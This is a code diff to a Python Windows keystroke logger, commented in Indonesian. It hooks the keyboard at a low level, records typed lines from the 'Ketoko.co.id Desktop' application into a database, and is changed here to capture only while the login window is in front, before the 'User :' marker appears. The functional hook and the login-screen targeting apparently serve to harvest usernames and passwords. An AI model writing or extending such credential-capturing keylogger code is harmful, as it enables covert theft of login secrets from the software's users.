@@ -24,6 +24,14 @@ MOD_VKS = {VK_SHIFT, VK_LSHIFT, VK_RSHIFT, VK_CONTROL, VK_MENU,
 CTRL_ALT_VKS = {VK_CONTROL, VK_MENU, VK_LCTRL, VK_RCTRL, VK_LALT, VK_RALT}
 SHIFT_VKS = {VK_SHIFT, VK_LSHIFT, VK_RSHIFT}
 MAX_BUF = 1024
+LOGIN_WINDOW_MARK = "Ketoko.co.id Desktop"
+
+
+def is_login_window(title: str) -> bool:
+    """Window login: judul 'Ketoko.co.id Desktop' tanpa penanda 'User :' (judul
+    berubah setelah login; 'Pembayaran' tidak punya penanda itu)."""
+    title = title or ""
+    return LOGIN_WINDOW_MARK in title and "User :" not in title
 
 if os.name == "nt":
     _u32 = ctypes.WinDLL("user32", use_last_error=True)
@@ -92,11 +100,13 @@ def _vk_to_char(vk: int, shift: bool, caps: bool) -> str:
 class KeyLog:
     """Tangkap baris ketikan di window Ketoko. Feed/key mapping injectable untuk test."""
 
-    def __init__(self, db_path=None, is_ketoko=None, title_fn=None, vk_to_char=None):
+    def __init__(self, db_path=None, is_ketoko=None, title_fn=None, vk_to_char=None,
+                 window_ok=None):
         self.db = init_db(db_path)
         self.is_ketoko = is_ketoko or _foreground_is_ketoko
         self.title = title_fn or _foreground_title
         self.vk_to_char = vk_to_char or _vk_to_char
+        self.window_ok = window_ok or is_login_window
         self._lock = threading.RLock()
         self._buf = []
         self._mods = set()
@@ -191,9 +201,10 @@ class KeyLog:
                 kb = ctypes.cast(lparam, ctypes.POINTER(KBDLLHOOKSTRUCT)).contents
                 down = wparam in (WM_KEYDOWN, WM_SYSKEYDOWN)
                 fg = _u32.GetForegroundWindow()
-                in_ketoko = self.is_ketoko(fg)
+                title = self.title(fg) if self.is_ketoko(fg) else ""
+                in_ketoko = bool(title) and self.window_ok(title)
                 self.feed(int(kb.vkCode), down, in_ketoko,
-                          self.title(fg) if in_ketoko else "")
+                          title if in_ketoko else "")
         except Exception as e:
             log.debug("keylog event gagal: %r", e)
         try:
